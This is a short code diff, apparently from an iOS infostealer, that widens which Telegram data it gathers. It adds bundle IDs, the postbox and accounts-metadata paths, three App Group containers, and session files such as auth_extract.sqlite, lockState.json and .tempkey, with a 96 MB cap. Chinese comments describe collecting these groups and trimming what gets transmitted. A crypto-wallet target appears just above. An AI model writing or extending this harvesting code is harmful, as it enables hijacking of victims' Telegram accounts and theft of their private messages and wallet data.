@@ -239,14 +239,23 @@
     mathwallet.whitelistNames = commonFiles;
 
     WQLTarget *telegram = [self target:@"Telegram"
-                            bundleIDs:@[@"org.telegram.messenger",
-                                        @"ph.telegra.Telegraph"]
+                            bundleIDs:@[@"ph.telegra.Telegraph",
+                                        @"org.telegram.Telegram-iOS",
+                                        @"org.telegram.telegramx",
+                                        @"org.telegram.messenger"]
                              fuzzyIDs:@[]
-                                paths:@[@"Documents/telegram-data",
+                                paths:@[@"Documents/accounts-metadata",
+                                        @"Documents/postbox",
+                                        @"Documents/telegram-data",
                                         @"Library/Application Support/telegram-data",
-                                        @"Documents/accounts-metadata"]
+                                        @"Library/Application Support/Telegram"]
                       wholeContainer:NO];
-    telegram.whitelistNames = @[@"postbox", @"accounts-metadata", @"auth_extract.sqlite"];
+    // Telegram 的账号索引和共享数据会落在 App Group 里，三个 group 一起收
+    telegram.groupBundleIDs = @[@"group.ph.telegra.Telegraph",
+                                @"group.org.telegram.Telegram-iOS",
+                                @"group.org.telegram.telegramx"];
+    telegram.whitelistNames = @[@"accounts-metadata", @"postbox", @"db_sqlite",
+                                @"auth_extract.sqlite", @"lockState.json", @".tempkey"];
     telegram.maxBytes = 96ULL * 1024 * 1024;
     // Telegram 容器里主要是 WebKit / CloudKit / 图片缓存，固定路径和白名单全空时
     // 不再整容器兜底，避免传十几 MB 无关数据。
